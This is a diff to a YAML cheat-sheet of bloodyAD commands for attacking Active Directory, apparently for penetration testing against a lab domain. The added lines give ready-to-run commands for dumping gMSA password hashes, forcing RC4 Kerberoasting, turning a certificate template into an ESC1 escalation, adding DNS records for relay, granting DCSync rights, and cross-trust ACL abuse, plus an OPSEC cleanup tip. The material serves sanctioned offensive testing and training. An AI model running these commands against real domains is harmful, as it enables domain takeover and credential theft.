@@ -209,7 +209,7 @@ commands:
       # ════════════════════════════════════════════════════════════════
 
       # bloodyAD: check how many machine accounts normal users can create (default 10)
-      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 get object 'DC=senshu,DC=sh' --attr ms-DS-MachineAccountQuota
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 get object 'DC=senshu,DC=local' --attr ms-DS-MachineAccountQuota
 
       # bloodyAD: create an attacker-controlled machine account to delegate from
       bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 add computer FAKE01 'FakePass123!'
@@ -295,7 +295,7 @@ commands:
       # ════════════════════════════════════════════════════════════════
 
       # bloodyAD: become owner of the domain object — unlocks WriteDACL on it
-      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 set owner 'DC=senshu,DC=sh' sec_user
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 set owner 'DC=senshu,DC=local' sec_user
 
       # bloodyAD: use WriteDACL (via ownership) to grant DCSync replication rights
       bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 add dcsync sec_user
@@ -319,8 +319,68 @@ commands:
       # bloodyAD: read the msDS-ManagedPassword blob — contains the current and previous NTLM hash
       bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 get object 'gmsa_account$' --attr msDS-ManagedPassword
 
+      # bloodyAD: dump raw binary blob (--raw) — pipe to gMSADumper or parse manually for NT hash
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 get search \
+        --filter '(sAMAccountName=gmsa_account$)' --attr 'msDS-ManagedPassword,msDS-ManagedPasswordId,sAMAccountName' --raw
+
       # nxc: enumerate and decode all readable gMSA passwords in the domain
       nxc ldap 10.10.10.27 -u sec_user -p 'P@ssw0rd' --gmsa
+
+      # ════════════════════════════════════════════════════════════════
+      # [KERBEROAST] GenericWrite — force RC4 downgrade for faster cracking
+      # ════════════════════════════════════════════════════════════════
+
+      # bloodyAD: set supported encryption to RC4 only (4 = RC4_HMAC) — hash becomes $krb5tgs$23$
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 set object targetuser msDS-SupportedEncryptionTypes -v 4
+
+      # ════════════════════════════════════════════════════════════════
+      # [ADCS] ESC4 — edit template to enable enrollee-supplied subject
+      # ════════════════════════════════════════════════════════════════
+
+      # bloodyAD: set msPKI-Certificate-Name-Flag to 1 (enrollee supplies subject → exploitable as ESC1)
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 set object 'CN=VulnTemplate,CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=senshu,DC=local' msPKI-Certificate-Name-Flag -v 1
+
+      # bloodyAD: grant sec_user enrollment rights on the template
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 msldap addenrollmentright VulnTemplate sec_user
+
+      # Then exploit as ESC1 with certipy — see ADCS-Exploitation.md
+
+      # ════════════════════════════════════════════════════════════════
+      # [DNS] Add DNS record — coerce authentication or Kerberos relay setup
+      # ════════════════════════════════════════════════════════════════
+
+      # bloodyAD: add A record pointing attacker hostname to attacker IP (authenticated users can do this)
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 add dnsRecord attacker 10.10.10.21
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 remove dnsRecord attacker 10.10.10.21
+
+      # ════════════════════════════════════════════════════════════════
+      # [gMSA] GenericWrite — add yourself to readers group, then read password
+      # ════════════════════════════════════════════════════════════════
+
+      # bloodyAD: add sec_user to the gMSA allowed readers (GenericWrite on gMSA object)
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 add gmsaGroup 'gmsa_account$' sec_user
+
+      # ════════════════════════════════════════════════════════════════
+      # [CROSS-TRUST] ACL abuse across domain trust (use SIDs — names won't resolve cross-domain)
+      # ════════════════════════════════════════════════════════════════
+
+      # Resolve trustee SID first: impacket-lookupsid senshu.local/sec_user:'P@ssw0rd'@10.10.10.27
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 add genericAll targetuser S-1-5-21-TRUSTEE-DOMAIN-SID-RID
+
+      # ════════════════════════════════════════════════════════════════
+      # [GROUP] GenericAll/GenericWrite — change group type for cross-domain membership
+      # Universal groups can hold members from other domains; Global cannot
+      # ════════════════════════════════════════════════════════════════
+
+      # bloodyAD: convert Global Security group → Universal Security (-2147483640)
+      # prerequisite: GenericWrite or GenericAll on the group object
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 set object "Target Group" groupType -v -2147483640
+
+      # ════════════════════════════════════════════════════════════════
+      # OPSEC: --bak flag — print restore commands before writing any attribute
+      # Always use on set object calls during engagements to generate cleanup commands
+      # ════════════════════════════════════════════════════════════════
+      bloodyAD -d senshu.local -u sec_user -p 'P@ssw0rd' --host 10.10.10.27 set object targetuser msDS-SupportedEncryptionTypes -v 4 --bak
 phase:
   - Exploitation
 target_os:
